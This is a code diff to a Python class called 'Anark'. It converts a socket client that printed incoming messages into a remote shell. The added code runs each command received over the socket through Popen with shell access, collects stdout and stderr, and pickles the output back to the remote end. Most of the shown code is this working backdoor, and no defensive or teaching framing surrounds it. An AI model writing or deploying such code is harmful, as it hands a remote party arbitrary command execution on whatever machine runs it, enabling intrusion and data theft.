@@ -1,5 +1,8 @@
 import socket
 from time import sleep
+import pickle
+import struct
+from subprocess import Popen, PIPE
 
 
 class Anark:
@@ -29,20 +32,34 @@ class Anark:
     def disconnect(self):
         self.sock.close()
 
+    def send_data(self, data: str):
+        data = pickle.dumps(data)
+        data = struct.pack('Q', len(data)) + data
+
+        i = 0
+        while i <= len(data):
+            self.sock.send(data[i:i+self.chunk])
+            i += self.chunk
+
     def shell(self):
         while True:
             try:
-                msg = self.sock.recv(self.chunk).decode('utf-8')
+                request = self.sock.recv(self.chunk).decode('utf-8')
 
             except Exception as e:
                 print(f"Error during excecution: {e}")
                 break
 
-            if msg == "q":
+            if request == "q":
                 break
 
             else:
-                print(f"msg> {msg}")
+                out = Popen(request, shell=PIPE, stdin=PIPE, stdout=PIPE,
+                            stderr=PIPE)
+                stdout = out.stdout.read() + out.stderr.read()
+                stdout = stdout.decode('utf-8')
+
+                self.send_data(stdout)
 
 
 if __name__ == "__main__":
